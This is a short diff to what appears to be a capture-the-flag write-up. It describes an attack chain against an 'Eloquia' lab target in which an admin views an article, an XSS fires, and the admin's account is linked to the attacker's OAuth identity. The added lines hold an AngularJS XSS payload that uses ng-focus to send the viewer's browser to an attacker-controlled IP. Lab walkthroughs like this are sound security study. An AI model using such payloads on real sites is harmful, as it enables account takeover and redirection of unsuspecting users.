@@ -177,6 +177,7 @@ Upon clicking `Login with qooqle` it sends a GET request to `/accounts/oauth2/qo
 
 So the attack path is try to get the admin to see the article to trigger the XSS chain eventually getting the admin to use a code i create which would link the admin's Eloquia account and my attacker qooqle identity
 
-
-
+```python
+<span tabindex="-1" autofocus ng-focus="$event.view.location='http://10.10.14.183/test.txt'">DefoNotXSS</span>
+```
 
